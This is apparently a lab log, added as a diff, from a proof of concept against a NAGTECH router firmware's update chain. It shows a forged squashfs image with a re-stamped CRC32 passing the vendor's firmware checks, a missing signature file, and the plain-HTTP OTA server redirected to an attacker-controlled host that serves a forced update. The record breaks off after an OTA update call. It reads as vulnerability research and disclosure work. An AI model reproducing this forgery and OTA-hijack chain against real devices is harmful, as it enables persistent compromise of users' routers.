@@ -1,0 +1,353 @@
+=== B03-16 lab runner ===
+readiness: board_name=bo-rt622-g31 ubus objects: cpe-tools cpe-tools.autoupdate cpe-tools.health cpe-tools.license cpe-tools.lpdet cpe-tools.mesh cpe-tools.passwd cpe-tools.rgb_led cpe-tools.watchdog cpe-tools.wireless dhcp dnsmasq file fwupdate iwinfo log network network.device network.interface network.interface.lan network.interface.loopback network.interface.wan network.interface.wan6 network.interface.wan_zcip network.wireless service session system uci umdns 
+{
+	"kernel": "6.1.0-50-arm64",
+	"hostname": "BO-RT622-G31",
+	"model": "BO-RT622-G31",
+	"board_name": "bo-rt622-g31",
+	"release": {
+		"distribution": "NAGTECH",
+		"version": "3.3.3",
+		"revision": "3.3.3-2512081045-1dcd4b66d5",
+		"codename": "easywrt",
+		"target": "mediatek/mt7981",
+		"description": "3.3.3-2512081045-1dcd4b66d5",
+		"builddate": "20251208"
+	}
+}
+fwupdate methods:
+'fwupdate' @0b464931
+	"check":{}
+	"update":{"force":"String","partition":"String","timeout":"Integer","attempts":"Integer","delay":"Integer"}
+	"test":{"file":"String","partition":"String"}
+	"state":{}
+### lab cmd 1  [uptime 73.96]
+--- system board
+{
+	"kernel": "6.1.0-50-arm64",
+	"hostname": "BO-RT622-G31",
+	"model": "BO-RT622-G31",
+	"board_name": "bo-rt622-g31",
+	"release": {
+		"distribution": "NAGTECH",
+		"version": "3.3.3",
+		"revision": "3.3.3-2512081045-1dcd4b66d5",
+		"codename": "easywrt",
+		"target": "mediatek/mt7981",
+		"description": "3.3.3-2512081045-1dcd4b66d5",
+		"builddate": "20251208"
+	}
+}
+--- fwupdate ubus object
+'fwupdate' @0b464931
+	"check":{}
+	"update":{"force":"String","partition":"String","timeout":"Integer","attempts":"Integer","delay":"Integer"}
+	"test":{"file":"String","partition":"String"}
+	"state":{}
+--- md5 of vendor update-chain components (busybox here has no sha256sum)
+ec294f56d0441ffdbab2f278537f185c  /sbin/fwupdated
+7e4962db0b0179b389c7228219b73492  /sbin/sysupgrade
+61fa894bcbc865a562fe402f507328f7  /usr/bin/fwtool
+9d19174c109da7b558b24badeb473dc7  /lib/upgrade/platform.sh
+b81bbc61305c24808a979a55d459a9c7  /lib/upgrade/fwtool.sh
+--- fetch vendor image from lab server
+-rw-r--r--    1 Admin    root      14121160 Dec 29 00:18 [0;0m/tmp/orig.bin[m
+7f2596561b32bd197242be0056edd183  /tmp/orig.bin
+--- [A] ubus call fwupdate test on the ORIGINAL vendor image
+{
+	"error_code": "3",
+	"error_message": "Error on checking firmware",
+	"check_code": "-10",
+	"check_message": "No Error"
+}
+--- [A] sysupgrade -T /tmp/orig.bin
+No Error
+Image check 'platform_check_image' failed.
+sysupgrade -T exit=10
+### lab cmd 1 exit 0
+### lab cmd 2  [uptime 79.33]
+--- fetch FORGED image: attacker-modified squashfs, vendor fwtool metadata block reused verbatim
+-rw-r--r--    1 Admin    root      14203096 Dec 29 00:18 [0;0m/tmp/tampered.bin[m
+7f2596561b32bd197242be0056edd183  /tmp/orig.bin
+9bc4fe2f8e328c89845c9efa1104121d  /tmp/tampered.bin
+--- [B] ubus call fwupdate test on the FORGED image
+{
+	"error_code": "3",
+	"error_message": "Error on checking firmware",
+	"check_code": "-5",
+	"check_message": "No Error"
+}
+--- [B] sysupgrade -T /tmp/tampered.bin   (web UI upload pre-check, same call as system_firmware.lua:30)
+No Error
+Image check 'platform_check_image' failed.
+sysupgrade -T exit=5
+--- what the vendor code calls the 'signature' of the forged image: /tmp/tampered.bin.signature
+cat: can't open '/tmp/tampered.bin.signature': No such file or directory
+### lab cmd 2 exit 1
+### lab cmd 3  [uptime 82.75]
+--- [C] 65536 random bytes: the only check that can fail is a structural one
+{
+	"error_code": "3",
+	"error_message": "Error on checking firmware",
+	"check_code": "-5",
+	"check_message": "No Error"
+}
+No Error
+Image check 'platform_check_image' failed.
+sysupgrade -T exit=5
+--- [C] same file with -F, the option fwupdated's OTA path always passes (sysupgrade:38, 206-208)
+No Error
+Image check 'platform_check_image' failed but --force given - will update anyway!
+sysupgrade -F -T exit=0
+--- [D] vendor image with the fwtool metadata/'signature' block stripped
+No Error
+Image check 'platform_check_image' failed.
+sysupgrade -T exit=5
+--- is metadata ever required? customid lock?
+/lib/upgrade/fwtool.sh:12:		[ "$REQUIRE_IMAGE_METADATA" = 1 -a "$FORCE" != 1 ] && {
+/lib/upgrade/fwtool.sh:15:		[ "$REQUIRE_IMAGE_METADATA" = 1 ] && return 1
+--- fwupdate ubus object
+'fwupdate' @0b464931
+	"check":{}
+	"update":{"force":"String","partition":"String","timeout":"Integer","attempts":"Integer","delay":"Integer"}
+	"test":{"file":"String","partition":"String"}
+	"state":{}
+--- signature verification tooling wired into sysupgrade?
+138:sysupgrade_image_check="platform_check_image fwtool_check_image"
+[0;0mcommon.sh[m                   [0;0mnand.sh[m
+[1;32mforce-defaults.sh[m           [1;32mplatform.sh[m
+[0;0mfwtool.sh[m                   [1;34mrestore.d[m
+[1;34mkeep.d[m                      [1;32msave-user-packages-list.sh[m
+[1;32mluci-add-conffiles.sh[m
+### lab cmd 3 exit 1
+### lab cmd 4  [uptime 121.30]
+--- [E] OTA check: vendor default URL is plain HTTP; name pinned to the lab on-path server via /etc/hosts
+uci fwupdate_xml_url exit=1 (non-zero = unset: fwupdated uses its built-in default URL)
+http://update.snr.systems/update.xml
+(lab) pinned update.snr.systems -> 192.168.1.2 in /etc/hosts
+127.0.0.1 localhost
+
+::1     localhost ip6-localhost ip6-loopback
+ff02::1 ip6-allnodes
+ff02::2 ip6-allrouters
+192.168.1.2 update.snr.systems
+{
+	"state": "NONE",
+	"message": ""
+}
+{
+	"version": "3.3.4-b0316poc",
+	"buildtime": "20261229",
+	"releasenotes": "B03-16 PoC: attacker-served update description",
+	"force": "1",
+	"need_update": "1",
+	"error_code": "0",
+	"error_message": "No Error"
+}
+check exit=0
+{
+	"state": "XML_DONE",
+	"message": ""
+}
+### lab cmd 4 exit 0
+### lab cmd 5  [uptime 407.54]
+--- [B2] FORGED image with the fwtool CRC32 re-stamped (unkeyed checksum recomputed by the attacker)
+-rw-r--r--    1 Admin    root      14203096 Dec 29 00:23 [0;0m/tmp/tampered.bin[m
+7f2596561b32bd197242be0056edd183  /tmp/orig.bin
+d4c8d584e60173602b11001633686475  /tmp/tampered.bin
+{
+	"error_code": "3",
+	"error_message": "Error on checking firmware",
+	"check_code": "-10",
+	"check_message": "No Error"
+}
+--- the file the vendor code calls the 'signature' of the forged image (/tmp/tampered.bin.signature):
+cat: can't open '/tmp/tampered.bin.signature': No such file or directory
+
+No Error
+Image check 'platform_check_image' failed.
+sysupgrade -T exit=10
+--- vendor image again, same call, for comparison
+{
+	"error_code": "3",
+	"error_message": "Error on checking firmware",
+	"check_code": "-10",
+	"check_message": "No Error"
+}
+### lab cmd 5 exit 0
+### lab cmd 6  [uptime 420.22]
+--- [F] lab step: QEMU virt has no NAND; load the MTD core and bind a text partition table over /proc/mtd
+ls: /proc/mtd: No such file or directory
+insmod mtd.ko rc=0
+-r--r--r--    1 Admin    root             0 Dec 29 00:23 [0;0m/proc/mtd[m
+[proc/mtd before bind]
+dev:    size   erasesize  name
+mount --bind rc=0
+[proc/mtd after bind]
+dev:    size   erasesize  name
+mtd0: 00100000 00020000 "BL2"
+mtd1: 00040000 00020000 "u-boot-env"
+mtd2: 00100000 00020000 "factory"
+mtd3: 08000000 00020000 "fwdi"
+mtd4: 06000000 00020000 "ubi"
+--- fw_printenv in the emulator:
+Cannot access MTD device /dev/mtd2: No such file or directory
+fw_printenv rc=1
+--- [A] vendor image
+{
+	"error_code": "0",
+	"error_message": "No Error",
+	"check_code": "0",
+	"check_message": "No Error"
+}
+--- [B] FORGED image
+{
+	"error_code": "0",
+	"error_message": "No Error",
+	"check_code": "0",
+	"check_message": "No Error"
+}
+--- [C] garbage
+{
+	"error_code": "3",
+	"error_message": "Error on checking firmware",
+	"check_code": "-5",
+	"check_message": "No Error"
+}
+--- sysupgrade -T on the FORGED image (platform_check_image -> fwupdate test, then fwtool_check_image)
+sysupgrade -T exit=0
+{  "supported_devices":["bo-rt622-g31"], "version": { "dist": "NAGTECH", "version": "3.3.3", "revision": "3.3.3-2512081045-1dcd4b66d5", "board": "mediatek", "customid": "" } }
+### lab cmd 6 exit 0
+### lab cmd 7  [uptime 453.85]
+--- [G] OTA path, before triggering: daemon, config, and what the device already fetched
+ 2590 Admin     5180 S    /usr/sbin/cpe-tools
+ 3468 Admin     4136 S    /usr/sbin/uhttpd -f -h /www -r BO-RT622-G31 -x /cgi-bin -u /ubus -t 150 -T 30 -k 20 -A 1 -n 3 -N 100 -p 0
+ 3568 Admin    73236 S    /sbin/fwupdated
+autoupdate.main=autoupdate
+autoupdate.main.enable='1'
+autoupdate.main.start='02:00'
+autoupdate.main.stop='05:00'
+autoupdate.main.period='12'
+autoupdate.main.mode='forced'
+autoupdate.main.act_check_count='15'
+autoupdate.main.act_check_duration='60'
+autoupdate.main.act_pkts_per_user_thresh='120'
+cpe-tools.communicator=communicator
+cpe-tools.communicator.enable='0'
+cpe-tools.communicator.role='controller'
+cpe-tools.communicator.broker_host='mqtt.snr.local'
+cpe-tools.communicator.broker_port='1883'
+cpe-tools.communicator.broker_keepalive='20'
+--- on-path server log lines so far are kept on the host (http_server.log)
+{
+	"version": "3.3.4-b0316poc",
+	"buildtime": "20261229",
+	"releasenotes": "B03-16 PoC: attacker-served update description",
+	"force": "1",
+	"need_update": "1",
+	"error_code": "0",
+	"error_message": "No Error"
+}
+check exit=0
+{
+	"state": "XML_DONE",
+	"message": ""
+}
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      1137/dropbear
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      3468/uhttpd
+tcp        0      0 0.0.0.0:443             0.0.0.0:*               LISTEN      3468/uhttpd
+tcp        0      0 :::22                   :::*                    LISTEN      1137/dropbear
+tcp        0      0 :::80                   :::*                    LISTEN      3468/uhttpd
+tcp        0      0 :::443                  :::*                    LISTEN      3468/uhttpd
+### lab cmd 7 exit 0
+### lab cmd 8  [uptime 456.54]
+--- [H] OTA UPDATE: ubus call fwupdate update against the plain-HTTP 'update server' (attacker)
+{
+	"version": "3.3.4-b0316poc",
+	"buildtime": "20261229",
+	"force_update": "0",
+	"error_code": "3",
+	"error_message": "Error on checking firmware"
+}
+update call exit=0
+--- state after update call:
+{
+	"state": "WAIT_DELAY",
+	"message": ""
+}
+ls: /tmp/fwupdate.zip: No such file or directory
+ls: /tmp/fwupdate.bin: No such file or directory
+expected md5 of the attacker image (tampered.bin): d4c8d584e60173602b11001633686475
+ 3568 Admin    73236 S    /sbin/fwupdated
+Tue Dec 29 00:18:17 2026 daemon.err fwupdated[3568]: Data not found
+Tue Dec 29 00:18:17 2026 daemon.err fwupdated[3568]: Data not found
+Tue Dec 29 00:18:18 2026 daemon.err fwupdated[3568]: Data not found
+Tue Dec 29 00:18:19 2026 daemon.err fwupdated[3568]: Data not found
+Tue Dec 29 00:18:56 2026 daemon.err fwupdated[3568]: Could not open mtd device
+Tue Dec 29 00:23:44 2026 daemon.err fwupdated[3568]: Cannot access MTD device /dev/mtd2: No such file or directory
+Tue Dec 29 00:23:45 2026 daemon.err fwupdated[3568]: Cannot access MTD device /dev/mtd2: No such file or directory
+Tue Dec 29 00:23:46 2026 daemon.err fwupdated[3568]: Cannot access MTD device /dev/mtd2: No such file or directory
+Tue Dec 29 00:23:55 2026 daemon.err fwupdated[3568]: Cannot access MTD device /dev/mtd2: No such file or directory
+Tue Dec 29 00:23:56 2026 daemon.err fwupdated[3568]: Data not found
+Tue Dec 29 00:24:28 2026 daemon.err fwupdated[3568]: Could not open mtd device
+Tue Dec 29 00:24:33 2026 daemon.err fwupdated[3568]: Data not found
+### lab cmd 8 exit 0
+### lab cmd 9  [uptime 512.15]
+--- diagnostics after the OTA attempt
+ls: /tmp/fwupdate.bin: No such file or directory
+ls: /tmp/fwupdate.zip: No such file or directory
+{
+	"state": "WAIT_DELAY",
+	"message": ""
+}
+Tue Dec 29 00:23:45 2026 daemon.err fwupdated[3568]: Cannot access MTD device /dev/mtd2: No such file or directory
+Tue Dec 29 00:23:46 2026 daemon.err fwupdated[3568]: Cannot access MTD device /dev/mtd2: No such file or directory
+Tue Dec 29 00:23:55 2026 daemon.err fwupdated[3568]: Cannot access MTD device /dev/mtd2: No such file or directory
+Tue Dec 29 00:23:56 2026 daemon.err fwupdated[3568]: Data not found
+Tue Dec 29 00:24:28 2026 daemon.err fwupdated[3568]: Could not open mtd device
+Tue Dec 29 00:24:33 2026 daemon.err fwupdated[3568]: Data not found
+Filesystem           1K-blocks      Used Available Use% Mounted on
+rootfs                  441928     52324    389604  12% /
+tmpfs                   500912     41772    459140   8% /tmp
+--- same archive fetched with the vendor curl
+curl rc=0 after 1s
+-rw-r--r--    1 Admin    root      14178725 Dec 29 00:25 [0;0m/tmp/x.zip[m
+69d8dca034467c0ccde879a6d9dee74b  /tmp/x.zip
+### lab cmd 9 exit 0
+### lab cmd 10  [uptime 601.36]
+--- [H2] OTA UPDATE again: watch the transient files in /tmp while fwupdated works
+{
+	"state": "WAIT_DELAY",
+	"message": ""
+}
+{
+	"version": "3.3.4-b0316poc",
+	"buildtime": "20261229",
+	"force_update": "0",
+	"error_code": "3",
+	"error_message": "Error on checking firmware"
+}
+update exit=0
+--- /tmp file sizes seen over time (unique):
+/tmp/fwupdate.bin: No
+3] /tmp/fwupdate.bin
+ls: /tmp/fwupdate*: No such file or directory
+Tue Dec 29 00:24:28 2026 daemon.err fwupdated[3568]: Could not open mtd device
+Tue Dec 29 00:24:33 2026 daemon.err fwupdated[3568]: Data not found
+Tue Dec 29 00:26:57 2026 daemon.err fwupdated[3568]: Could not open mtd device
+Tue Dec 29 00:26:59 2026 daemon.err fwupdated[3568]: Data not found
+### lab cmd 10 exit 0
+### lab cmd 11  [uptime 684.07]
+--- [H3] OTA UPDATE, payload advertised as a plain image (archive=0)
+{
+	"state": "WAIT_DELAY",
+	"message": ""
+}
+{
+	"version": "3.3.4-b0316poc",
+	"buildtime": "20261229",
+	"force_update": "0",
+	"error_code": "0",
+	"error_message": "No Error"
+}
+update exit=0
